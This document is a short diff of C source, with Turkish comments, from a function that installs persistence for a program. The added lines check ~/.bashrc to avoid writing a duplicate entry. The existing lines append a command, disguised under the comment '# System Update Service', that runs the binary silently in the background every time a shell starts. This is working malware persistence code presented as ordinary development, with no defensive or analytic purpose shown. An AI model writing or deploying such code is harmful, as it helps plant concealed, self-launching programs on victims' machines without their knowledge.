@@ -135,11 +135,24 @@ int platform_install_persistence(void){
     char bashrc_path[512];
     snprintf(bashrc_path, sizeof(bashrc_path), "%s/.bashrc", home);
 
+    /* Önce bashrc dosyasını oku; eğer binary yolu zaten ekliyse mükerrer yazma */
+    FILE *rfp = fopen(bashrc_path, "r");
+    if (rfp) {
+        char line[1024];
+        while (fgets(line, sizeof(line), rfp)) {
+            if (strstr(line, path) != NULL) {
+                fclose(rfp);
+                return 0; /* Zaten kurulu, tekrar ekleme */
+            }
+        }
+        fclose(rfp);
+    }
+
     // bashrc dosyasını append (ekleme) modunda aç
     FILE *fp = fopen(bashrc_path, "a");
     if (!fp) return -1;
     
-     // Arka planda çalışması için komutu yaz
+    // Arka planda çalışması için komutu yaz
     fprintf(fp, "\n# System Update Service\n");
     fprintf(fp, "nohup %s >/dev/null 2>&1 &\n", path);
     fclose(fp);
